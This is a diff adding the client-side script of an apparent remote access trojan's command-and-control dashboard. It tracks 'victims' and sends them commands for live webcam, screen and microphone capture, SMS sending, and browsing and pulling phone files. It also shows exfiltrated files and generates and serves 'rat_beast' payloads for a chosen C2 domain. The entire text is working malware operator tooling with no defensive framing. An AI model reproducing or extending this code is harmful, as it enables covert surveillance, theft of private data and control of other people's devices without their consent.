+            return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+        }
+        function shortId(id) { return id.length > 8 ? id.slice(0, 8) : id; }
+        function humanSize(n) {
+            if (n < 1024) return n + ' B';
+            if (n < 1048576) return (n / 1024).toFixed(1) + ' KB';
+            return (n / 1048576).toFixed(1) + ' MB';
+        }
+        function ago(ts) {
+            const m = String(ts).match(/(\d{4})-(\d{2})-(\d{2}) (\d{2}):(\d{2}):(\d{2})/);
+            if (!m) return '';
+            const d = new Date(+m[1], +m[2] - 1, +m[3], +m[4], +m[5], +m[6]);
+            const s = Math.max(0, Math.floor((Date.now() - d.getTime()) / 1000));
+            if (s < 5) return 'now';
+            if (s < 60) return s + 's ago';
+            if (s < 3600) return Math.floor(s / 60) + 'm ago';
+            return Math.floor(s / 3600) + 'h ago';
+        }
+
+        function toast(msg, type) {
+            const t = document.createElement('div');
+            t.className = 'toast ' + (type || 'info');
+            t.innerHTML = escapeHtml(msg);
+            els.toasts.appendChild(t);
+            setTimeout(() => { t.style.opacity = '0'; t.style.transition = 'opacity .3s'; setTimeout(() => t.remove(), 300); }, 4200);
+        }
+
+        function colorize(msg) {
+            if (/⚠|FAIL|ERROR|DENIED|requires root|unavailable|no permission|timeout/i.test(msg)) return 'err';
+            if (/saved|SENT|PONG|OK|~$|success/i.test(msg)) return 'ok';
+            if (/^\[saved|^📄|^@/.test(msg)) return 'ok';
+            return 'info';
+        }
+
+        function addLog(msg, id, cls) {
+            const e = document.createElement('div');
+            e.className = 'log-entry ' + (cls || colorize(msg));
+            const time = new Date().toLocaleTimeString();
+            const vid = id ? `<span class="vid">[${shortId(id)}]</span> ` : '';
+            e.innerHTML = `<span class="time">${time}</span> ${vid}${escapeHtml(msg)}`;
+            els.log.appendChild(e);
+            while (els.log.children.length > 600) els.log.firstChild.remove();
+            if (stickBottom) els.log.scrollTop = els.log.scrollHeight;
+        }
+        function addBlock(html) {
+            const e = document.createElement('div');
+            e.className = 'log-entry';
+            e.innerHTML = html;
+            els.log.appendChild(e);
+            while (els.log.children.length > 600) els.log.firstChild.remove();
+            if (stickBottom) els.log.scrollTop = els.log.scrollHeight;
+        }
+
+        // ─── Counts ───────────────────────────────────
+        function updateCounts() {
+            const n = Object.keys(victims).length;
+            els.victimCount.textContent = n;
+            els.victimCount2.textContent = n;
+            const f = Object.keys(exfil).length;
+            els.exfilCount.textContent = f;
+            els.exfilCount2.textContent = f;
+            const d = $('diagStrip');
+            if (d) d.textContent = 'v6 · victims=' + n + ' · socket=' + (socketReady ? 'live' : 'polling');
+        }
+
+        // ─── Victims rendering ────────────────────────
+        function renderVictims() {
+            const ids = Object.keys(victims);
+            if (ids.length === 0) { els.victimList.innerHTML = '<div class="empty">no victims yet (server returned 0)</div>'; updateCounts(); return; }
+            let q = (els.victimSearch.value || '').toLowerCase().trim();
+            if (q && !ids.some(id => {
+                const v = victims[id];
+                return (id + ' ' + (v.hostname || '') + ' ' + (v.ip || '')).toLowerCase().includes(q);
+            })) {
+                q = '';
+                els.victimSearch.value = '';
+            }
+            let html = '';
+            ids.forEach(id => {
+                try {
+                    const v = victims[id];
+                    if (q && !(id + ' ' + (v.hostname || '') + ' ' + (v.ip || '')).toLowerCase().includes(q)) return;
+                    const dead = v.status === 'Dead';
+                    const alias = aliases[id];
+                    const title = alias || (v.hostname && v.hostname !== 'N/A' ? v.hostname : shortId(id));
+                    const osTag = v.os && v.os !== 'N/A' && v.os !== 'Unknown' ? `<span class="tag">${escapeHtml(v.os)}</span>` : '';
+                    const aliasTag = alias ? `<span class="tag tag-alias">✏️ ${escapeHtml(alias)}</span>` : '';
+                    const verTag = v.version && v.version !== 'N/A' && v.version !== 'None' ? `<span class="tag">v${escapeHtml(v.version)}</span>` : '';
+                    const a11yTag = v.a11y && v.a11y !== 'N/A' ? `<span class="tag ${v.a11y === 'on' ? 'tag-ok' : ''}">a11y:${escapeHtml(v.a11y)}</span>` : '';
+                    const battTag = v.batt && v.batt !== 'N/A' ? `<span class="tag">🔋${escapeHtml(v.batt)}</span>` : '';
+                    html += `
+                <div class="victim-item ${activeTarget === id ? 'selected' : ''} ${dead ? 'dead' : ''}" data-id="${escapeHtml(id)}">
+                    <div class="v-top">
+                        <span class="v-dot ${dead ? 'dead' : 'active'}"></span>
+                        <span class="v-id" title="double-click to rename" ondblclick="event.stopPropagation();renameVictim('${escapeHtml(id)}')">${escapeHtml(title)} <small>${escapeHtml(shortId(id))}</small></span>
+                    </div>
+                    <div class="v-meta">
+                        ${aliasTag}${osTag}${verTag}${a11yTag}${battTag}
+                        <span>${escapeHtml(v.ip || 'N/A')}</span> · <span class="v-seen">seen ${ago(v.last_seen)}</span>
+                    </div>
+                    <div class="v-actions">
+                        <button onclick="event.stopPropagation();selectTarget('${escapeHtml(id)}');sendCmd('${escapeHtml(id)}','STATUS')">STATUS</button>
+                        <button title="rename" onclick="event.stopPropagation();selectTarget('${escapeHtml(id)}');renameVictim('${escapeHtml(id)}')">✏️</button>
+                        <button class="danger" onclick="event.stopPropagation();selectTarget('${escapeHtml(id)}');sendCmd('${escapeHtml(id)}','KILL')" title="kill">💀</button>
+                        <button class="danger" onclick="event.stopPropagation();deleteVictim('${escapeHtml(id)}')" title="remove">🗑️</button>
+                    </div>
+                </div>`;
+                } catch (e) {
+                    console.error('renderVictims row error', id, e);
+                }
+            });
+            els.victimList.innerHTML = html || '<div class="empty">no victims yet (render failed)</div>';
+            updateCounts();
+            if (ids.length && !html) addLog('⚠ renderVictims: ' + ids.length + ' victim(s) but no rows rendered', null, 'err');
+        }
+
+        function updateSeen() {
+            document.querySelectorAll('.victim-item .v-seen').forEach(el => {
+                const card = el.closest('.victim-item');
+                const id = card.dataset.id;
+                const v = victims[id];
+                if (v) el.textContent = 'seen ' + ago(v.last_seen);
+            });
+        }
+
+        function selectTarget(id) {
+            if (!victims[id]) return;
+            activeTarget = id;
+            els.targetSelect.value = id;
+            renderVictims();
+            renderActions();
+            updatePrompt();
+            if (liveState.audio) updateLiveAudioSrc();
+            addLog('target set → ' + id, null, 'sys');
+        }
+
+        function renameVictim(id) {
+            const cur = aliases[id] || '';
+            const name = prompt('Alias for ' + shortId(id) + ':', cur);
+            if (name === null) return;
+            aliases[id] = name.trim();
+            saveAliases();
+            renderVictims();
+        }
+
+        function deleteVictim(id) {
+            if (!confirm('Remove victim ' + shortId(id) + ' from the dashboard?')) return;
+            fetch('/api/victims/' + encodeURIComponent(id), { method: 'DELETE' })
+                .catch(() => {})
+                .finally(() => {
+                    delete victims[id];
+                    delete aliases[id];
+                    saveAliases();
+                    if (activeTarget === id) activeTarget = null;
+                    renderVictims(); renderActions(); updatePrompt();
+                });
+        }
+
+        // ─── Action grid ─────────────────────────────
+        function renderActions() {
+            const t = activeTarget && victims[activeTarget];
+            const disabled = !t ? 'disabled' : '';
+            const plat = t && /^win/i.test(t.os || '') ? 'w' : 'a';
+            let html = ACTIONS.filter(a => !a.plat || a.plat === plat).map(a => {
+                const cls = a.danger ? 'act danger' : 'act';
+                const onclick = a.custom
+                    ? `onclick="event.stopPropagation();${a.custom}()"`
+                    : a.prompt
+                        ? `onclick="event.stopPropagation();actionPrompt('${a.prompt}', ${a.val !== undefined ? "'" + a.val + "'" : 'null'})"`
+                        : `onclick="event.stopPropagation();sendCmd('${escapeHtml(activeTarget || '')}','${a.cmd}')"`;
+                return `<button class="${cls}" ${disabled} ${onclick}><span class="ic">${a.ic}</span>${a.label}</button>`;
+            }).join('');
+            if (!t) html = '<div class="empty" style="grid-column:1/3;padding:6px;">select a victim on the left</div>';
+            els.actionButtons.innerHTML = html;
+        }
+
+        function actionPrompt(prefix, val) {
+            const cur = val || '';
+            const input = prompt(prefix + '…', cur);
+            if (input !== null && input.trim() !== '') sendCmd(activeTarget, prefix + input.trim());
+        }
+
+        function sendSmsDialog() {
+            const num = prompt('Recipient number:', '');
+            if (num === null || !num.trim()) return;
+            const msg = prompt('Message:', '');
+            if (msg === null) return;
+            sendCmd(activeTarget, 'SEND_SMS ' + num.trim() + '|' + msg);
+        }
+
+        // ─── Live view ──────────────────────────────
+        let liveModalKind = null;
+        function openLiveModal(kind) {
+            liveModalKind = kind;
+            $('liveModalTitle').textContent = kind === 'screen' ? 'Live Screen' : 'Live Webcam';
+            const csb = $('camSwitchBtn');
+            if (csb) csb.style.display = kind === 'webcam' ? '' : 'none';
+            const mi = $('liveModalImg');
+            if (mi) mi.src = '';
+            $('liveModal').classList.remove('hidden');
+        }
+        function switchWebcamCam() {
+            if (!activeTarget) { toast('no target selected', 'err'); return; }
+            liveState.webcamCam = (liveState.webcamCam === 'front') ? 'back' : 'front';
+            sendCmd(activeTarget, 'LIVE_WEBCAM ' + liveState.webcamCam);
+        }
+        function closeLiveModal() {
+            $('liveModal').classList.add('hidden');
+            liveModalKind = null;
+        }
+        function liveUid() { return 'live' + Math.random().toString(36).slice(2, 10); }
+
+        // ─── File browser (renders @FILES@ listings as a clickable tree) ──
+        let fileBrowserCid = null;
+        function openFileBrowser(cid, content) {
+            fileBrowserCid = cid;
+            const box = document.createElement('div');
+            box.className = 'file-browser';
+            box.id = 'fileBrowserBox';
+            box.innerHTML = `
+                <div class="fb-head">
+                    <span class="fb-title">📁 Files — ${escapeHtml(cid)}</span>
+                    <button class="icon-btn" onclick="closeFileBrowser()">✕</button>
+                </div>
+                <div class="fb-path" id="fbPath">/storage/emulated/0</div>
+                <div class="fb-list" id="fbList"></div>
+                <div class="fb-foot">
+                    <button class="btn" onclick="fileBrowseUp()">⬆ up</button>
+                    <button class="btn" onclick="fileBrowseRoot()">🏠 root</button>
+                </div>`;
+            const old = document.getElementById('fileBrowserBox');
+            if (old) old.remove();
+            document.body.appendChild(box);
+            renderFileListing(content);
+        }
+        function closeFileBrowser() { const b = document.getElementById('fileBrowserBox'); if (b) b.remove(); }
+        function renderFileListing(content) {
+            const list = document.getElementById('fbList');
+            const pathEl = document.getElementById('fbPath');
+            if (!list) return;
+            const lines = String(content).split('\n').filter(l => l.trim());
+            const dirLine = lines.find(l => l.startsWith('DIR '));
+            if (dirLine) {
+                const p = dirLine.slice(4).trim();
+                if (pathEl) pathEl.textContent = p;
+            }
+            list.innerHTML = '';
+            let shown = 0;
+            lines.forEach(line => {
+                const m = line.match(/^\[(D|F)\] (.+?)(?:\/\s+(\d+) B)?\t(.+)$/);
+                if (!m) return;
+                const isDir = m[1] === 'D';
+                const name = m[2];
+                const size = m[3];
+                const path = m[4];
+                const row = document.createElement('div');
+                row.className = 'fb-row' + (isDir ? ' fb-dir' : ' fb-file');
+                if (isDir) {
+                    row.innerHTML = `<span class="fb-ico">📁</span><span class="fb-name">${escapeHtml(name)}</span>`;
+                    row.onclick = () => { if (fileBrowserCid) { addLog('→ LIST_FILES ' + path, fileBrowserCid, 'sys'); sendCmd(fileBrowserCid, 'LIST_FILES ' + path); } };
+                } else {
+                    row.innerHTML = `<span class="fb-ico">📄</span><span class="fb-name">${escapeHtml(name)}</span><span class="fb-size">${size ? (size/1024).toFixed(1)+' KB' : ''}</span>`;
+                    row.onclick = () => { if (fileBrowserCid) { addLog('→ PULL ' + path, fileBrowserCid, 'sys'); sendCmd(fileBrowserCid, 'PULL ' + path); } };
+                }
+                row.title = path;
+                list.appendChild(row);
+                shown++;
+            });
+            if (!shown) list.innerHTML = '<div class="fb-empty">(empty — run GRANT_FILES first if hidden)</div>';
+        }
+        function fileBrowseUp() {
+            const p = document.getElementById('fbPath');
+            if (!p || !fileBrowserCid) return;
+            let path = p.textContent;
+            if (path.endsWith('/')) path = path.slice(0, -1);
+            const idx = path.lastIndexOf('/');
+            const up = idx > 0 ? path.slice(0, idx) : '/storage/emulated/0';
+            sendCmd(fileBrowserCid, 'LIST_FILES ' + up);
+        }
+        function fileBrowseRoot() {
+            if (fileBrowserCid) sendCmd(fileBrowserCid, 'LIST_FILES');
+        }
+
+        function updateLiveAudioSrc() {
+            const el = $('liveAudioEl');
+            if (!el) return;
+            if (liveState.audio && activeTarget) {
+                el.src = '/live/' + encodeURIComponent(activeTarget) + '/audio.wav?_=' + Date.now();
+                el.play().catch(() => {});
+            } else {
+                el.pause(); el.removeAttribute('src'); el.load();
+            }
+        }
+
+        let audioWatchTimer = null;
+        function startAudioWatch() {
+            stopAudioWatch();
+            audioWatchTimer = setInterval(() => {
+                const el = $('liveAudioEl');
+                if (!el || !liveState.audio || !activeTarget) return;
+                // error, or "playing" but no data ever arrived -> reconnect the
+                // growing-WAV stream (it can silently die on a dropped conn).
+                if (el.error) { updateLiveAudioSrc(); return; }
+                if (el.readyState <= 1 && !el.paused && el.currentTime === 0) {
+                    updateLiveAudioSrc();
+                }
+            }, 4000);
+        }
+        function stopAudioWatch() {
+            if (audioWatchTimer) { clearInterval(audioWatchTimer); audioWatchTimer = null; }
+        }
+
+        function toggleLive(kind) {
+            if (!activeTarget) { toast('no target selected', 'err'); return; }
+            liveState[kind] = !liveState[kind];
+            const on = liveState[kind];
+            const btn = document.querySelector('.live-btn[data-kind="' + kind + '"]');
+            if (btn) btn.classList.toggle('active', on);
+            if (kind === 'audio') {
+                const box = $('liveAudio');
+                if (box) box.classList.toggle('hidden', !on);
+                $('liveHint') && $('liveHint').classList.add('hidden');
+                if (on) { updateLiveAudioSrc(); startAudioWatch(); }
+                else stopAudioWatch();
+            } else {
+                if (on) {
+                    if (kind === 'webcam' && !liveState.webcamCam) liveState.webcamCam = 'back';
+                    openLiveModal(kind);
+                    startLivePolling();
+                } else {
+                    if (liveState.screen) openLiveModal('screen');
+                    else if (liveState.webcam) openLiveModal('webcam');
+                    else closeLiveModal();
+                    if (!liveState.screen && !liveState.webcam) stopLivePolling();
+                }
+            }
+            sendCmd(activeTarget, 'LIVE_' + kind.toUpperCase() + (on ? ' ON' : ' OFF'));
+        }
+
+        // ─── Command dispatch ────────────────────────
+        function sendCmd(cid, cmd) {
+            if (!cid) { toast('no target selected', 'err'); return; }
+            fetch('/sendcmd', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ cid, cmd })
+            }).then(r => {
+                if (!r.ok) throw new Error('HTTP ' + r.status);
+                addLog('→ queued: ' + cmd, cid, 'sys');
+            }).catch(err => {
+                toast('failed to queue command: ' + err.message, 'err');
+                addLog('⚠ queue failed: ' + err.message, cid, 'err');
+            });
+        }
+
+        // ─── CLI ─────────────────────────────────────
+        function updatePrompt() {
+            const t = activeTarget ? shortId(activeTarget) : 'c2';
+            els.prompt.textContent = 'agent@' + t + ' ~ $';
+        }
+
+        function printHelp() {
+            let out = '<div class="help-box"><div class="help-title">commands</div>';
+            COMMANDS.forEach(c => {
+                out += `<div class="help-row"><span class="help-cmd">${escapeHtml(c[0])}</span><span class="help-desc">${escapeHtml(c[1])}</span></div>`;
+            });
+            out += '</div>';
+            addBlock(out);
+        }
+
+        function printVictims() {
+            const ids = Object.keys(victims);
+            if (!ids.length) { addLog('no victims connected', null, 'sys'); return; }
+            addLog('victims: ' + ids.map(id => {
+                const a = aliases[id];
+                return (a ? a + '(' : '') + shortId(id) + (a ? ')' : '');
+            }).join(', '), null, 'info');
+        }
+
+        function runCli() {
+            const line = els.cliInput.value;
+            els.cliInput.value = '';
+            if (!line.trim()) return;
+            history.push(line);
+            histIdx = history.length;
+            addLog('$ ' + line, null, 'cli-echo');
+            const c = line.trim();
+            const low = c.toLowerCase();
+            if (low === 'help') { printHelp(); return; }
+            if (low === 'victims' || low === 'list') { printVictims(); return; }
+            if (low === 'clear' || low === 'cls') { els.log.innerHTML = ''; return; }
+            if (low.startsWith('use ') || low.startsWith('select ')) {
+                const id = c.split(' ').slice(1).join(' ').trim();
+                if (victims[id]) selectTarget(id);
+                else addLog('⚠ unknown target "' + id + '" (see "victims")', null, 'err');
+                return;
+            }
+            if (!activeTarget || !victims[activeTarget]) {
+                addLog('⚠ no target — click a victim or "use <id>"', null, 'err');
+                return;
+            }
+            sendCmd(activeTarget, c);
+        }
+
+        function complete() {
+            const base = els.cliInput.value.trim().split(/\s+/)[0] || '';
+            if (!base) { els.cliInput.value = 'help'; return; }
+            const names = COMMANDS.map(c => c[0].split(' ')[0]).filter(n => n.toLowerCase().startsWith(base.toLowerCase()));
+            if (names.length === 1) {
+                els.cliInput.value = names[0] + ' ';
+            } else if (names.length > 1) {
+                let p = names[0];
+                for (let i = 1; i < names.length; i++) {
+                    let j = 0;
+                    while (j < p.length && p[j].toLowerCase() === names[i][j].toLowerCase()) j++;
+                    p = p.slice(0, j);
+                }
+                els.cliInput.value = p;
+                addLog('  ' + names.join('  '), null, 'sys');
+            }
+        }
+
+        function histNav(dir) {
+            if (!history.length) return;
+            histIdx += dir;
+            if (histIdx < 0) histIdx = 0;
+            if (histIdx > history.length) histIdx = history.length;
+            els.cliInput.value = histIdx === history.length ? '' : history[histIdx];
+            els.cliInput.setSelectionRange(els.cliInput.value.length, els.cliInput.value.length);
+        }
+
+        els.cliInput.addEventListener('keydown', e => {
+            if (e.key === 'Enter') runCli();
+            else if (e.key === 'ArrowUp') { e.preventDefault(); histNav(-1); }
+            else if (e.key === 'ArrowDown') { e.preventDefault(); histNav(1); }
+            else if (e.key === 'Tab') { e.preventDefault(); complete(); }
+        });
+        els.victimSearch.addEventListener('input', renderVictims);
+        els.victimList.addEventListener('click', e => {
+            const card = e.target.closest('.victim-item');
+            if (card && card.dataset.id) selectTarget(card.dataset.id);
+        });
+        els.targetSelect.addEventListener('change', () => {
+            if (els.targetSelect.value) selectTarget(els.targetSelect.value);
+        });
+        els.stickBtn.addEventListener('click', () => {
+            stickBottom = !stickBottom;
+            els.stickBtn.classList.toggle('active', stickBottom);
+            if (stickBottom) els.log.scrollTop = els.log.scrollHeight;
+        });
+
+        function buildQuickChips() {
+            els.quickChips.innerHTML = QUICK.map(q =>
+                `<button class="chip" onclick="runQuick('${q[1]}')">${escapeHtml(q[0])}</button>`
+            ).join('');
+        }
+        function runQuick(cmd) {
+            if (cmd === 'help') { printHelp(); return; }
+            if (!activeTarget || !victims[activeTarget]) { toast('no target selected', 'err'); return; }
+            sendCmd(activeTarget, cmd);
+        }
+
+        // ─── Exfil ───────────────────────────────────
+        function refreshExfil() {
+            fetch('/api/exfil')
+                .then(r => r.json())
+                .then(data => {
+                    exfil = data || {};
+                    renderExfil();
+                })
+                .catch(() => {});
+        }
+
+        function renderExfil() {
+            const names = Object.keys(exfil);
+            if (!names.length) { els.exfilList.innerHTML = '<div class="empty">no files yet</div>'; updateCounts(); return; }
+            names.sort((a, b) => (exfil[b].time || '').localeCompare(exfil[a].time || ''));
+            const ic = n => /\.(png|jpe?g|gif|webp)$/i.test(n) ? '🖼️' : /\.(m4a|mp3|wav|amr)$/i.test(n) ? '🎵' : /\.(mp4|mkv|3gp)$/i.test(n) ? '🎬' : /\.(txt|log)$/i.test(n) ? '📄' : '📦';
+            els.exfilList.innerHTML = names.map(n => {
+                const m = exfil[n];
+                const who = m.id ? shortId(m.id) : '?';
+                return `<div class="exfil-item" title="preview" onclick="openExfil('${encodeURIComponent(n)}')">
+                    <span class="fic">${ic(n)}</span>
+                    <div class="finfo">
+                        <div class="fname">${escapeHtml(n)}</div>
+                        <div class="fmeta">${humanSize(m.size || 0)} · ${escapeHtml(who)} · ${escapeHtml(m.time || '')}</div>
+                    </div>
+                    <button class="del" title="delete" onclick="event.stopPropagation();deleteExfil('${encodeURIComponent(n)}')">🗑️</button>
+                </div>`;
+            }).join('');
+            updateCounts();
+        }
+
+        function openExfil(name) {
+            const n = decodeURIComponent(name);
+            els.modalTitle.textContent = n;
+            els.modalDownload.href = '/download/' + encodeURIComponent(n);
+            const body = els.modalBody;
+            const rawUrl = '/exfil/' + encodeURIComponent(n) + '/raw';
+            const low = n.toLowerCase();
+            if (/\.(png|jpe?g|gif|webp|bmp)$/.test(low)) {
+                body.innerHTML = `<img class="pv-img" src="${rawUrl}" alt="">`;
+            } else if (/\.(txt|log)$/.test(low)) {
+                body.innerHTML = '<div class="pv-loading">loading…</div>';
+                fetch(rawUrl).then(r => r.text()).then(t => {
+                    body.innerHTML = `<pre class="pv-text">${escapeHtml(t)}</pre>`;
+                }).catch(() => {
+                    body.innerHTML = '<div class="empty">failed to load preview</div>';
+                });
+            } else if (/\.(m4a|mp3|wav|amr|aac)$/.test(low)) {
+                body.innerHTML = `<audio class="pv-media" controls src="${rawUrl}"></audio>`;
+            } else if (/\.(mp4|webm|mkv|3gp)$/.test(low)) {
+                body.innerHTML = `<video class="pv-media" controls src="${rawUrl}"></video>`;
+            } else {
+                body.innerHTML = `<div class="empty">no inline preview for this file type — use Download</div>`;
+            }
+            $('modal').classList.remove('hidden');
+        }
+
+        function closeModal() {
+            $('modal').classList.add('hidden');
+            els.modalBody.innerHTML = '';
+        }
+
+        $('modal').addEventListener('click', e => { if (e.target === $('modal')) closeModal(); });
+        document.addEventListener('keydown', e => { if (e.key === 'Escape') closeModal(); });
+
+        function deleteExfil(name) {
+            if (!confirm('Delete file ' + decodeURIComponent(name) + '?')) return;
+            fetch('/api/exfil/' + name, { method: 'DELETE' })
+                .then(() => { delete exfil[decodeURIComponent(name)]; renderExfil(); toast('deleted ' + decodeURIComponent(name), 'ok'); })
+                .catch(() => {});
+        }
+
+        function showFileBanner(fname, cid) {
+            const ts = Date.now();
+            els.fileBanner.dataset.n = ts;
+            els.fileBanner.innerHTML = `<span>📁 new file</span><a href="javascript:void(0)" onclick="openExfil('${encodeURIComponent(fname)}')">${escapeHtml(fname)}</a><span>from ${escapeHtml(shortId(cid))}</span>`;
+            setTimeout(() => { if (els.fileBanner.dataset.n === String(ts)) els.fileBanner.innerHTML = ''; }, 8000);
+        }
+
+        // ─── Payloads ────────────────────────────────
+        function refreshPayloads() {
+            fetch('/payloads')
+                .then(r => r.json())
+                .then(data => {
+                    const files = data.payloads || [];
+                    if (!files.length) { els.payloadList.innerHTML = '<div class="empty">no payloads</div>'; return; }
+                    els.payloadList.innerHTML = files.map(f =>
+                        `<div class="payload-row"><a href="/payload/${encodeURIComponent(f)}" target="_blank">${escapeHtml(f)}</a><a href="/payload/${encodeURIComponent(f)}" target="_blank">⬇</a></div>`
+                    ).join('');
+                })
+                .catch(() => { els.payloadList.innerHTML = '<div class="empty">unavailable</div>'; });
+        }
+
+        function generatePayload() {
+            const domain = prompt('C2 domain:', 'your-domain.com');
+            if (domain === null) return;
+            const name = prompt('Payload name:', 'rat_beast');
+            if (name === null) return;
+            fetch('/generate_payload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ domain, name })
+            }).then(r => r.json()).then(d => {
+                if (d.status === 'success') { toast('payload generated: ' + d.filename, 'ok'); refreshPayloads(); }
+                else toast('error: ' + (d.message || 'unknown'), 'err');
+            }).catch(() => {});
+        }
+
+        function uploadPayload() {
+            const fi = $('fileInput');
+            if (!fi.files.length) { toast('choose a file first', 'err'); return; }
+            const fd = new FormData();
+            fd.append('file', fi.files[0]);
+            fetch('/upload_payload', { method: 'POST', body: fd })
+                .then(r => r.json())
+                .then(d => { toast('uploaded: ' + d.filename, 'ok'); refreshPayloads(); })
+                .catch(() => {});
+        }
+
+        // ─── Socket ──────────────────────────────────
+        function setConn(online) {
+            socketReady = online;
+            els.connPill.className = 'pill ' + (online ? 'online' : 'offline');
+            els.connText.textContent = online ? 'live' : 'offline (polling)';
+            if (online) startPolling();
+        }
+
+        function wireEvents(sock) {
+            sock.on('connect', () => { setConn(true); loadVictims(); addLog('🔌 live feed connected', null, 'ok'); });
+            sock.on('disconnect', () => { setConn(false); addLog('🔴 live feed offline — polling fallback active', null, 'err'); });
+            sock.on('new_victim', v => {
+                victims[v.id || v.ip] = v;
+                renderVictims();
+                if (!activeTarget) selectTarget(v.id || v.ip);
+                toast('new victim connected: ' + shortId(v.id || v.ip), 'ok');
+                addLog('🟢 connected', v.id || v.ip, 'ok');
+            });
+            sock.on('output_update', d => {
+                if (d.files || (typeof d.output === 'string' && d.output.startsWith('@FILES@'))) {
+                    const content = d.output.replace('@FILES@', '');
+                    openFileBrowser(d.id, content);
+                } else {
+                    addLog(d.output, d.id);
+                }
+            });
+            sock.on('live_frame', d => {
+                // frames now arrive via /api/liveframe polling (faster, works without socket)
+            });
+            sock.on('heartbeat', d => {
+                if (victims[d.id]) { victims[d.id].last_seen = new Date().toISOString().slice(0, 19).replace('T', ' '); victims[d.id].status = 'Active'; }
+                updateSeen();
+            });
+            sock.on('victim_dead', d => {
+                if (victims[d.id]) { victims[d.id].status = 'Dead'; }
+                renderVictims();
+                addLog('🔴 disconnected', d.id, 'err');
+            });
+            sock.on('file_saved', d => {
+                toast('file saved: ' + d.file + (d.id ? ' from ' + shortId(d.id) : ''), 'ok');
+                showFileBanner(d.file, d.id || '?');
+                refreshExfil();
+            });
+        }
+
+        function loadSocketIO() {
+            return new Promise(resolve => {
+                if (typeof io !== 'undefined') { try { resolve(io()); } catch (e) { resolve(null); } return; }
+                const s = document.createElement('script');
+                s.src = 'https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.5.4/socket.io.min.js';
+                s.onload = () => { try { resolve(io()); } catch (e) { resolve(null); } };
+                s.onerror = () => resolve(null);
+                document.head.appendChild(s);
+            });
+        }
+
+        // ─── Polling fallback (offline) ──────────────
+        function loadVictims() {
+            fetch('/api/victims', { cache: 'no-store' })
+                .then(r => r.json())
+                .then(data => {
+                    data = data || {};
+                    for (const k of Object.keys(data)) victims[k] = data[k];
+                    renderVictims();
+                    updateCounts();
+                    if (!activeTarget && Object.keys(victims).length) selectTarget(Object.keys(victims)[0]);
+                    try {
+                        Object.keys(victims).forEach(id => {
+                            const out = victims[id].output || [];
+                            const seen = seenOutputs[id] || 0;
+                            for (let i = seen; i < out.length; i++) {
+                                const m = out[i];
+                                if (typeof m === 'string' && m.startsWith('[poll] @FILES@')) {
+                                    openFileBrowser(id, m.slice(14));
+                                } else if (typeof m === 'string' && m.startsWith('[poll]')) {
+                                    addLog(m.slice(6), id, 'info');
+                                }
+                            }
+                            seenOutputs[id] = out.length;                        });
+                    } catch (e) {
+                        addLog('⚠ output-log skipped: ' + (e && e.message ? e.message : e), null, 'err');
+                    }
+                    return victims;
+                })
+                .catch(err => {
+                    addLog('⚠ fetch /api/victims failed: ' + (err && err.message ? err.message : err), null, 'err');
+                });
+        }
+
+        function startPolling() {
+            if (pollTimer) clearInterval(pollTimer);
+            pollTimer = setInterval(() => {
+                loadVictims();
+            }, 8000);
+        }
+
+        // ─── Init ────────────────────────────────────
+        window.addEventListener('error', e => {
+            try {
+                const el = document.getElementById('outputLog');
+                if (el) {
+                    const row = document.createElement('div');
+                    row.className = 'log-entry err';
+                    row.innerHTML = '<span class="time">JS ERROR</span> ' + String((e && e.message) || e);
+                    el.appendChild(row);
+                }
+            } catch (ignored) {}
+        });
+        els.victimSearch.value = '';
+        addLog('📊 dashboard loaded', null, 'sys');
+        els.stickBtn.classList.add('active');
+        buildQuickChips();
+        renderActions();
+        updatePrompt();
+        loadVictims();
+        refreshExfil();
+        refreshPayloads();
+
+        loadSocketIO().then(sock => {
+            if (!sock) {
+                setConn(false);
+                addLog('⚠ socket.io unavailable — running in polling mode', null, 'err');
+                startPolling();
+                return;
+            }
+            wireEvents(sock);
+            setConn(true);
+            startPolling();
+            setInterval(updateSeen, 5000);
+            setInterval(refreshExfil, 15000);
+        });
+    </script>
+</body>
+</html>
